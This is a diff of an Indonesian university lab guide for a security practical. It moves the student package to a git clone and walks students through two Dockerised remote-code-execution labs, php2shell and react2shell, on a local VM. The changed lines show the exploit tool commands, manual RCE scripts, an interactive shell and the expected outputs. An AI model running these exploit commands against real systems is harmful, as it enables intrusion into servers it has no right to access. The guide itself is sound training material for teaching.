@@ -11,7 +11,7 @@
 Setelah ZIP diekstrak di dalam VM Ubuntu, cukup 3 perintah:
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa
+cd ~/pertemuan-9-ti216
 bash install.sh --all            # install Docker + jalankan Lab 1 & 2 sekaligus
 ```
 
@@ -64,7 +64,7 @@ Setelah selesai, buka `LEMBAR-JAWABAN.md`, isi, lalu ikuti panduan lengkap di ba
 | Disk bebas | 30 GB | 50 GB |
 | Sistem operasi host | Windows 10/11, Linux, atau macOS | — |
 | Internet | Ya (unduh ISO, image Docker, paket npm) | Koneksi stabil |
-| Paket tugas | `tugas-9-paket-mahasiswa.zip` dari dosen | — |
+| Paket tugas | repo GitHub `Agressiv1njector/pertemuan-9-ti216` (via `git clone`) | — |
 
 Cek dukungan virtualisasi:
 
@@ -156,69 +156,46 @@ curl -s -o /dev/null -w '%{http_code}\n' https://ubuntu.com   # harus 200
 
 ---
 
-## 5. Memindahkan paket tugas ke dalam VM
+## 5. Download paket tugas ke dalam VM (git clone — TANPA unzip)
 
-Pilih **salah satu** cara berikut.
-
-### Cara 1 — Shared folder (paling mudah)
-Letakkan `tugas-9-paket-mahasiswa.zip` di folder yang sudah di-share (lihat catatan di §2/§3). Di VM:
-
-```bash
-# VMware
-cp /mnt/hgfs/<nama-folder>/tugas-9-paket-mahasiswa.zip ~/
-
-# VirtualBox
-cp /media/sf_<nama-folder>/tugas-9-paket-mahasiswa.zip ~/
-```
-
-### Cara 2 — SCP dari komputer fisik
-Cek IP VM dengan `hostname -I` (mis. `192.168.175.177`). Dari **host** (PowerShell / Terminal):
-
-```bash
-scp tugas-9-paket-mahasiswa.zip mahasiswa@192.168.175.177:~/
-```
-
-Pastikan VM dapat di-PING dari host. Jika tidak, ganti Network Adapter ke **Bridged Adapter** di pengaturan VM.
-
-### Cara 3 — Drag & drop
-Aktifkan guest tools/open-vm-tools, lalu tarik file ZIP dari host ke Desktop VM.
-
-### Ekstrak paket
+Pastikan VM punya internet, lalu jalankan di terminal VM:
 
 ```bash
 cd ~
-unzip tugas-9-paket-mahasiswa.zip
-cd tugas-9-paket-mahasiswa
+git clone https://github.com/Agressiv1njector/pertemuan-9-ti216.git
+cd pertemuan-9-ti216
 ls -la
 ```
 
-Isi paket:
+> Kalau `git` belum ada: `sudo apt update && sudo apt install -y git` (installer `install.sh` juga otomatis memasang `git`).
+
+Isi folder hasil clone (sesuai GitHub):
 
 ```
-tugas-9-paket-mahasiswa/
+pertemuan-9-ti216/
 ├── BACA-DULU.txt
-├── PANDUAN-MULAI-DARI-NOL.md / .pdf   <- panduan ini
-├── install.sh                         <- installer + jalankan lab (flag --lab-1/--lab-2/--all/--force)
+├── PANDUAN.md                         <- panduan ini
+├── README.md                          <- ringkasan & quick start
+├── install.sh                         <- installer + jalankan lab (flag --lab-1/--lab-2/--all/--force/--down)
 ├── LEMBAR-JAWABAN.md                  <- template jawaban
-├── SHA256SUMS                         <- cek integritas paket
-├── tugas-pertemuan-9.md / .pdf        <- lembar tugas
-└── tugas-9/                           <- docker compose + evidence
+├── php2shell/                         <- Lab A (docker compose + evidence)
+└── react2shell/                       <- Lab B (docker compose + evidence)
 ```
 
-Cek integritas (opsional):
+Cek versi (opsional):
 
 ```bash
-sha256sum -c SHA256SUMS
+git -C ~/pertemuan-9-ti216 log -1 --oneline
 ```
 
 ---
 
 ## 6. Install otomatis (`install.sh`) — jalankan sekali
 
-Satu script sudah **include semuanya**: Docker Engine, Compose plugin, buildx, `git`, `curl`, `unzip`, `python3-requests`, grup `docker`, lalu membangun container lab dan menjalankan uji otomatis.
+Satu script sudah **include semuanya**: Docker Engine, Compose plugin, buildx, `git`, `curl`, `python3-requests`, grup `docker`, lalu membangun container lab dan menjalankan uji otomatis.
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa
+cd ~/pertemuan-9-ti216
 bash install.sh --all
 ```
 
@@ -229,6 +206,7 @@ bash install.sh --lab-1        # hanya php2shell (:8090)
 bash install.sh --lab-2        # hanya react2shell (:3005)
 bash install.sh --force        # reset container/volume/image + install ulang + rebuild
 bash install.sh --lab-2 --force # contoh gabungan flag
+bash install.sh --down         # matikan semua container lab
 bash install.sh --help         # daftar semua flag
 ```
 
@@ -268,17 +246,17 @@ docker ps --format 'table {{.Names}}\t{{.Status}}\t{{.Ports}}'
 
 ## 7. Praktikum Lab A — php2shell (CVE-2026-109619)
 
-Vuln: **session upload progress poisoning + LFI → RCE/shell** di PHP 8.4.26 (sebelum fix 8.4.27).  
-Bukan form upload backdoor / p0wny-shell.  
+Vuln: **pre-RINIT session deserialization + LFI → RCE/shell** di PHP 8.4.26 (sebelum fix 8.4.27).  
+Lab ini **tidak punya form upload / file `upload.php`** — endpoint multipart dan LFI sama-sama di `view.php`.  
 Tool: [`4nuxd/php2shell`](https://github.com/4nuxd/php2shell) → `tools/php2shell.py`.
 
 ### 7.1 Siapkan container
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa
+cd ~/pertemuan-9-ti216
 bash install.sh --lab-1
 # atau manual:
-cd tugas-9/php2shell && docker compose up -d --build && docker compose ps
+cd php2shell && docker compose up -d --build && docker compose ps
 ```
 
 Status harus **Up**. Alamat yang dipakai:
@@ -371,13 +349,13 @@ Output: `www-data` · `/var/www/html` · `Linux <id-container> ... x86_64 GNU/Li
 ### 7.3 Reproduksi dengan TOOL (`php2shell.py`)
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa/tugas-9/php2shell
+cd ~/pertemuan-9-ti216/php2shell
 
 > **Target URL:** kalau perintah dijalankan **di dalam VM**, pakai `http://127.0.0.1:8090`.  
 > Kalau dijalankan **dari komputer fisik / host** yang mengakses VM lewat jaringan, ganti ke IP VM, mis. `http://192.168.175.175:8090` (cek IP VM dengan `hostname -I`).
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa/tugas-9/php2shell/tools
+cd ~/pertemuan-9-ti216/php2shell/tools
 
 # 1) probe CVE-2026-109619 -> lapor VULNERABLE + jalankan id via __wakeup()
 python3 php2shell.py cve109619 -t http://127.0.0.1:8090/ -c 'id'
@@ -405,7 +383,7 @@ Dalam shell interaktif: `id`, `whoami`, `pwd`, `uname -a`, `ls -la`, `cd /tmp`, 
 Uji otomatis sekali jalan:
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa/tugas-9/php2shell
+cd ~/pertemuan-9-ti216/php2shell
 ./test-php2shell.sh
 cat evidence/php2shell-hasil-uji.txt
 ```
@@ -434,10 +412,10 @@ Output kunci:
 ### 8.1 Siapkan container
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa
+cd ~/pertemuan-9-ti216
 bash install.sh --lab-2
 # atau manual:
-cd tugas-9/react2shell && docker compose up -d --build
+cd react2shell && docker compose up -d --build
 for i in $(seq 1 60); do curl -sf http://127.0.0.1:3005/ >/dev/null && { echo READY; break; }; sleep 1; done
 ```
 
@@ -470,7 +448,7 @@ Output RCE dikirim balik sebagai **base64** di header `X-Action-Redirect: /login
 Script `manual-rce.sh` sudah disertakan dan sudah diuji:
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa/tugas-9/react2shell
+cd ~/pertemuan-9-ti216/react2shell
 ./manual-rce.sh "id"                     # perintah 1
 ./manual-rce.sh "whoami"
 ./manual-rce.sh "cat /etc/hostname"
@@ -532,7 +510,7 @@ Output: `uid=0(root) gid=0(root) groups=0(root),0(root),...`
 ### 8.3 Reproduksi dengan TOOL (`react2shell.py`)
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa/tugas-9/react2shell/tools
+cd ~/pertemuan-9-ti216/react2shell/tools
 python3 react2shell.py -u http://127.0.0.1:3005/
 # dari host: python3 react2shell.py -u http://192.168.175.175:3005/
 ```
@@ -554,7 +532,7 @@ ls -la /app
 Atau semua sekaligus (dari folder `react2shell`, bukan `tools`):
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa/tugas-9/react2shell
+cd ~/pertemuan-9-ti216/react2shell
 ./test-react2shell.sh http://127.0.0.1:3005/
 # dari host: ./test-react2shell.sh http://192.168.175.175:3005/
 cat evidence/react2shell-hasil-uji.txt
@@ -600,35 +578,32 @@ Output kunci:
    cp LEMBAR-JAWABAN.md LEMBAR-JAWABAN-<NIM>.md
    ```
 
-2. Isi **LEMBAR-JAWABAN-<NIM>.md**:
-   - identitas & spesifikasi VM,
-   - output `docker compose ps` kedua lab,
-   - tabel hasil perintah Lab A & Lab B (salin output asli, jangan mengarang),
-   - daftar screenshot,
-   - jawaban **5 pertanyaan pengamanan** (lihat `tugas-pertemuan-9.pdf` bagian 8),
-   - checksum evidence, kendala & solusi.
+2. Isi **LEMBAR-JAWABAN-<NIM>.md** (3 bagian identitas + **5 soal** sesuai template):
+   - soal 1: lingkungan & `docker compose ps` kedua lab,
+   - soal 2: output Lab A (`cve109619`, `exploit`, `scan`),
+   - soal 3: output Lab B (`react2shell.py`),
+   - soal 4: analisis dua chain RCE,
+   - soal 5: mitigasi + `sha256sum` evidence.
 
 3. Buat arsip pengumpulan:
 
    ```bash
-   zip -r tugas-9-<NIM>.zip \
+   zip -r pertemuan-9-<NIM>.zip \
      LEMBAR-JAWABAN-<NIM>.md \
      bukti \
-     tugas-9/php2shell/evidence \
-     tugas-9/react2shell/evidence
-   sha256sum tugas-9-<NIM>.zip
+     php2shell/evidence \
+     react2shell/evidence
+   sha256sum pertemuan-9-<NIM>.zip
    ```
 
-4. Kumpulkan: **`tugas-9-<NIM>.zip`** + file PDF lembar tugas (bila diminta) sesuai kanal yang ditentukan dosen.
-
-> Rubrik penilaian ada di `tugas-pertemuan-9.pdf` bagian 7: container (20), bukti php2shell (20), bukti react2shell (25), playbook/output (15), jawaban pengamanan (20).
+4. Kumpulkan: **`pertemuan-9-<NIM>.zip`** sesuai kanal yang ditentukan dosen.
 
 ---
 
 ## 10. Bersihkan setelah selesai
 
 ```bash
-cd ~/tugas-9-paket-mahasiswa/tugas-9/php2shell && docker compose down
+cd ~/pertemuan-9-ti216/php2shell && docker compose down
 cd ../react2shell && docker compose down -v
 ```
 
@@ -663,10 +638,10 @@ Jangan hapus folder `evidence/` sebelum ZIP dibuat. Matikan VM lewat menu guest 
 - [ ] Lab A: exploit `RCE CONFIRMED` + `id` = `www-data`, scan `VULNERABLE`.
 - [ ] Lab B: `id` = `root`, `.download` menghasilkan file 13 byte.
 - [ ] Minimal 2 screenshot tersimpan di `bukti/`.
-- [ ] `LEMBAR-JAWABAN-<NIM>.md` lengkap dengan 5 jawaban pengamanan.
+- [ ] `LEMBAR-JAWABAN-<NIM>.md` lengkap dengan 5 soal.
 - [ ] `sha256sum` evidence dicatat.
-- [ ] ZIP final dibuat & dicek (`unzip -t tugas-9-<NIM>.zip`).
-- [ ] Container dimatikan (`docker compose down`) setelah ZIP dibuat.
+- [ ] ZIP final dibuat & dicek (`python3 -m zipfile -t pertemuan-9-<NIM>.zip`).
+- [ ] Container dimatikan (`bash install.sh --down`) setelah ZIP dibuat.
 
 ---
 
